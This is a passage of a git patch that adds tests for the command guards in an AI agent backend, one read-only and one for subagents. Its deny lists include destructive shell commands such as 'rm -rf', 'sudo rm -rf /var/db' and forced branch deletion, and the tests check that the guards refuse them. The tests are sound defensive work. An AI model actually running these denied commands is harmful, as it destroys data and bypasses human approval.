++++ b/apps/dpi-backend/tests/readonly-guard.test.ts
+@@ -0,0 +1,30 @@
++// @ts-nocheck — executed by tsx; the .ts import specifier is not valid for tsc's node16 resolution.
++import { readonlyGuard } from "../src/jobs";
++
++const allow = [
++  "git status --porcelain",
++  "git diff --stat",
++  "python3 -m unittest discover -s tests",
++  "grep -rn directive README.md",
++  "cat wiki/templates/entity-page.md",
++];
++const deny = [
++  "echo hi > file.txt",
++  "rm -rf tests",
++  "git commit -m x",
++  "git checkout -- .",
++  "sed -i '' s/a/b/ README.md",
++  "gh pr create --draft",
++  "curl -o out.bin https://example.com",
++  "cp a b",
++];
++
++let bad = 0;
++for (const cmd of allow) {
++  try { readonlyGuard({ command: cmd }); } catch (e) { bad++; console.log("WRONGLY DENIED:", cmd, "-", (e as Error).message); }
++}
++for (const cmd of deny) {
++  try { readonlyGuard({ command: cmd }); bad++; console.log("WRONGLY ALLOWED:", cmd); } catch { /* expected */ }
++}
++console.log(bad === 0 ? `readonly guard: ${allow.length} allowed, ${deny.length} denied, 0 errors` : `${bad} failures`);
++process.exit(bad === 0 ? 0 : 1);
+diff --git a/apps/dpi-backend/tests/subagent-guard.test.ts b/apps/dpi-backend/tests/subagent-guard.test.ts
+new file mode 100644
+index 0000000..a6742cc
+--- /dev/null
++++ b/apps/dpi-backend/tests/subagent-guard.test.ts
+@@ -0,0 +1,38 @@
++import { test } from "node:test";
++import assert from "node:assert/strict";
++import { subagentCommandGuard } from "../src/jobs.js";
++
++/**
++ * A subagent's bash has no phase to park on, so the guard is a hard boundary, not a prompt: anything
++ * the classifier would ask a human about is refused, and the refusal says where the command belongs.
++ */
++test("a subagent may run what the engine runs unattended", () => {
++  for (const command of [
++    "git status --short",
++    "python3 -m unittest discover -s tests",
++    "git push -u origin sop1/issue-4",
++    "gh pr create --draft --title x --body y",
++  ]) {
++    assert.doesNotThrow(() => subagentCommandGuard({ command }), command);
++  }
++});
++
++test("a destructive command is refused and pointed at the escalate phase", () => {
++  assert.throws(() => subagentCommandGuard({ command: "rm -rf build" }), (e: Error) => {
++    assert.match(e.message, /Needs a person/);
++    assert.match(e.message, /deletes files/);
++    assert.match(e.message, /escalate/);
++    return true;
++  });
++  assert.throws(() => subagentCommandGuard({ command: "git branch -D sop1/issue-1" }), /Needs a person/);
++  assert.throws(() => subagentCommandGuard({ command: "gh pr merge 12 --squash" }), /Needs a person/);
++});
++
++test("a tier-4 command is refused with no approval path offered", () => {
++  assert.throws(() => subagentCommandGuard({ command: "sudo rm -rf /var/db" }), (e: Error) => {
++    assert.match(e.message, /Refused/);
++    assert.match(e.message, /no approval path/);
++    assert.doesNotMatch(e.message, /declare/, "sudo is not something a phase can ask for");
++    return true;
++  });
++});
+-- 
+2.56.1
+
